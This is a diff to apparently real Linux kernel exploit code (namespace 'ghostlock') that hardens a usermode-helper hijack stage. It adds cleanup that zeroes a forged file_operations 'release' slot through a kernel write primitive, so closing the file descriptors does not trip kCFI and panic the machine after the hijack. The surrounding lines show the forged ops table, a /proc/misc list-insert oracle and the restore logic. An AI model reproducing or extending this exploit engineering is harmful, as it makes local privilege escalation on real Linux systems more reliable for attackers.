@@ -33,6 +33,7 @@
 #include "support/cpu_facts.h"
 #include "support/decls.hpp"
 #include "support/fatal_error.hpp"
+#include "support/native_resource.hpp"
 #include "support/run_state.hpp"
 #include "vrko/vrko_tag.h"
 
@@ -1183,6 +1184,22 @@ namespace ghostlock::session::backend {
             int32_t fdc = -1;
             int32_t fdd = -1;
             bool carrier_ready = false;
+            /* On 5.10 the forged file_operations table starts at page+0x820;
+             * its `release` member is at +0x80 = C, the same word as C.minor
+             * and C.get. After the get-enable write C.get holds
+             * debugfs_u64_get; closing fd_c/fd_d would invoke it as ->release
+             * and trip kCFI (measured: panic after handoff complete). Clear the
+             * word through the carrier before the fds close. */
+            bool carrier_release_armed = false;
+            const auto clear_carrier_release = [&]() {
+                if (!carrier_release_armed || fdc < 0 || fdd < 0) return;
+                if (carrier_write(fdc, fdd, page_base + support::kCarrierCOff, 0)) {
+                    carrier_release_armed = false;
+                }
+            };
+            const auto clear_carrier_release_on_exit =
+                    support::make_scope_exit([&]() noexcept { clear_carrier_release(); });
+            (void) clear_carrier_release_on_exit;
             /* Pre-open oracle: /proc/misc's head is the real list's first
              * minor until our insert puts C there. Readable only while
              * permissive (i.e. after W1); when the read fails, fall back to
@@ -1523,11 +1540,14 @@ namespace ghostlock::session::backend {
                     pr_warning("umh stage: carrier get-enable failed; insert "
                                "missed (attempt %d/%d)\n", attempt,
                                carrier_attempts);
+                    /* Best effort: the file's release slot overlaps C. */
+                    (void) carrier_write(fdc, fdd, c, 0);
                     fd_c.reset();
                     fd_d.reset();
                     support::discard_prebuilt_page();
                     continue;
                 }
+                carrier_release_armed = true;
                 if (lab_trace) { pr_info("lab: carrier trace get-enable ok, oracle begin\n"); fflush(stdout); }
                 lab_stop_here("get");
                 uintptr_t got = 0;
@@ -1547,6 +1567,7 @@ namespace ghostlock::session::backend {
                      * retrying could double-link the list. Stop this run. */
                     pr_warning("umh stage: carrier oracle failed got=0x%zx; "
                                "not retrying\n", static_cast<size_t>(got));
+                    clear_carrier_release();
                     fd_c.reset();
                     fd_d.reset();
                     support::discard_prebuilt_page();
@@ -1750,6 +1771,7 @@ namespace ghostlock::session::backend {
                 pr_warning("umh stage: hijack incomplete; not triggering\n");
                 restore_host();
                 (void) restore_list();
+                clear_carrier_release();
                 stop_threads();
                 return StageResult::Failed;
             }
@@ -1786,6 +1808,7 @@ namespace ghostlock::session::backend {
 
             restore_host();
             (void) restore_list();
+            clear_carrier_release();
             stop_threads();
             if (!marker_seen) {
                 master.reset();
